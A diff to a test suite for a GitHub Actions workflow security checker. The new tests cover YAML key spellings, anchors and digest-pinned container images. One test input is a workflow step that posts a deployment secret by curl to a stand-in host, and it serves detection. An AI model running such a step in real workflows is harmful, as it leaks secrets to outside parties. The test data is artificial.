@@ -120,7 +120,7 @@ describe('workflowFindings', () => {
 
   it('reports literal container credentials and a password inside a URL', () => {
     const container = (password: string) =>
-      CLEAN.replace('    runs-on: ubuntu-latest\n', `    runs-on: ubuntu-latest\n    container:\n      image: ghcr.io/example/app\n      credentials:\n        username: ci\n        password: ${password}\n`);
+      CLEAN.replace('    runs-on: ubuntu-latest\n', `    runs-on: ubuntu-latest\n    container:\n      image: ghcr.io/example/app@sha256:${'a'.repeat(64)}\n      credentials:\n        username: ci\n        password: ${password}\n`);
     expect(rules(container('hunter2-real-password'))).toEqual(['13:credential-value']);
     expect(rules(container('ci-placeholder-registry'))).toEqual([]);
     const url = (value: string) => CLEAN.replace('NODE_ENV: test', `DATABASE_URL: ${value}`);
@@ -316,5 +316,93 @@ describe('RELEASE_POLICY', () => {
       '18:environment',
     ]);
     expect(strict(RELEASE.replace('  push:', '  pull_request_target:'))).toEqual(['3:privileged-trigger']);
+  });
+});
+
+// Block-style YAML has several ways to write the same key or value. GitHub's own parser
+// (@actions/workflow-parser 0.3.62) accepts each form below, so the check must read it too.
+describe('workflowFindings, other spellings GitHub accepts', () => {
+  const STEP = '      - run: npm test\n';
+  const step = (text: string) => rules(CLEAN.replace(STEP, text));
+  const inJob = (text: string) => rules(CLEAN.replace('    runs-on: ubuntu-latest\n', `    runs-on: ubuntu-latest\n${text}`));
+
+  it('reads an expression that closes on a later line, and reports the line it opens on', () => {
+    expect(step('      - run: |\n          curl -d "${{\n            secrets.DEPLOY\n          }}" https://example.test\n')).toEqual(['18:secret-expression']);
+    expect(step('      - run: "echo ${{\n          secrets.DEPLOY }}"\n')).toEqual(['17:secret-expression']);
+    expect(step('      - run: echo ${{\n          github.token }}\n      - run: echo ${{ secrets.X }}\n')).toEqual(['17:secret-expression', '19:secret-expression']);
+    expect(step('      - run: echo ${{\n          github.sha }}\n')).toEqual([]);
+  });
+
+  it('reads the whole github context as the job token it holds', () => {
+    const echo = (expr: string) => step(`      - run: echo "\${{ ${expr} }}"\n`);
+    for (const expr of ['toJSON(github)', 'toJSON( GitHub )', "join(github.*, ' ')", "github[format('to{0}', 'ken')]", 'github[env.NAME]', '(github).token']) {
+      expect(echo(expr), expr).toEqual(['17:secret-expression']);
+    }
+    for (const expr of ['github.sha', "github['sha']", 'github . sha', 'toJSON(github.event)', 'inputs.github', 'inputs.github-host', 'steps.github.outputs.x', "hashFiles('.github/x')"]) {
+      expect(echo(expr), expr).toEqual([]);
+    }
+  });
+
+  it('reads secrets, environment, uses, env and credentials under a quoted key', () => {
+    expect(rules(`${CLEAN}  deploy:\n    uses: ./.github/workflows/deploy.yml\n    "secrets": inherit\n`)).toEqual(['20:secret-expression']);
+    expect(inJob("    'environment': production\n")).toEqual(['9:environment']);
+    expect(step('      - "uses": someone/action@main\n')).toEqual(['17:unpinned-action']);
+    expect(rules(CLEAN.replace('    env:\n', '    "env":\n').replace('ci-placeholder-app-0001', 'sk-live-0000'))).toEqual(['10:credential-value']);
+    expect(inJob(`    container:\n      image: node:24@sha256:${'a'.repeat(64)}\n      "credentials":\n        password: hunter2\n`)).toEqual(['12:credential-value']);
+    const named = CLEAN.replace('    runs-on: ubuntu-latest\n', '    runs-on: ubuntu-latest\n    environment:\n      "name": github-pages\n');
+    expect(workflowFindings(named, { ...PAGES_DEPLOY_POLICY })).toEqual([]);
+  });
+
+  it('leaves a quoted key alone inside a script, where it is text', () => {
+    expect(step('      - run: |\n          cat > app.json <<EOF\n          { "a": 1,\n            "environment": "production",\n            "secrets": [] }\n          EOF\n')).toEqual([]);
+  });
+
+  it('reads past a YAML anchor on a key, a value or a block', () => {
+    expect(rules(CLEAN.replace('    env:\n', '    env: &shared\n').replace('ci-placeholder-app-0001', 'sk-live-0000'))).toEqual(['10:credential-value']);
+    expect(step('      - &pin uses: someone/action@main\n')).toEqual(['17:unpinned-action']);
+    expect(step(`      - uses: &pin actions/checkout@${SHA}\n`)).toEqual(['17:persisted-credentials']);
+    expect(step('      - run: &script |\n          # ${{ secrets.TOKEN }}\n')).toEqual(['18:secret-expression']);
+  });
+
+  it('reads an env block that opens a step, and an action named on the line after its key', () => {
+    expect(step('      - env:\n          API_KEY: sk-live-0000\n        run: npm test\n')).toEqual(['18:credential-value']);
+    expect(step('      - uses:\n          someone/action@main\n')).toEqual(['17:unpinned-action']);
+  });
+});
+
+describe('workflowFindings, the images a job runs in', () => {
+  const DIGEST = `@sha256:${'a'.repeat(64)}`;
+  const inJob = (text: string) => rules(CLEAN.replace('    runs-on: ubuntu-latest\n', `    runs-on: ubuntu-latest\n${text}`));
+
+  it('reports a job container or a service by tag', () => {
+    expect(inJob('    container: node:24\n')).toEqual(['9:unpinned-action']);
+    expect(inJob('    container:\n      image: node:24\n')).toEqual(['10:unpinned-action']);
+    expect(inJob('    services:\n      db:\n        image: postgres:16\n      cache:\n        "image": redis:8\n')).toEqual(['11:unpinned-action', '13:unpinned-action']);
+  });
+
+  it('accepts an image pinned to its digest', () => {
+    expect(inJob(`    container: 'node:24${DIGEST}'\n`)).toEqual([]);
+    expect(inJob(`    container:\n      image: node:24${DIGEST}\n    services:\n      db:\n        image: postgres:16${DIGEST}\n`)).toEqual([]);
+  });
+
+  it('reports an image whose digest it cannot see', () => {
+    expect(inJob('    container: ${{ matrix.image }}\n')).toEqual(['9:unpinned-action']);
+    expect(inJob('    container: { image: node:24 }\n')).toEqual(['9:unpinned-action']);
+    expect(inJob('    container:\n      node:24\n')).toEqual(['9:unpinned-action']);
+    expect(inJob('    container:\n      image:\n        node:24\n')).toEqual(['10:unpinned-action']);
+  });
+
+  it('leaves alone an input, a variable or a script line with the same name', () => {
+    const input = `      - uses: someone/action@${SHA}\n        with:\n          container: web\n          image: web:1\n`;
+    const script = '      - run: |\n          services:\n            db:\n              image: web:1\n          container: web\n';
+    expect(rules(CLEAN.replace('      - run: npm test\n', input + script))).toEqual([]);
+    expect(rules(CLEAN.replace('NODE_ENV: test', 'container: web'))).toEqual([]);
+  });
+
+  it("fails when the PostgreSQL service of this repository's CI loses its digest", () => {
+    const ci = readFileSync(new URL('ci.yml', WORKFLOWS), 'utf8');
+    const tagged = ci.replace(/(image: postgres:[\d.]+)@sha256:[0-9a-f]{64}/, '$1');
+    expect(tagged).not.toBe(ci);
+    expect(workflowFindings(tagged).map((f) => f.rule)).toEqual(['unpinned-action']);
   });
 });
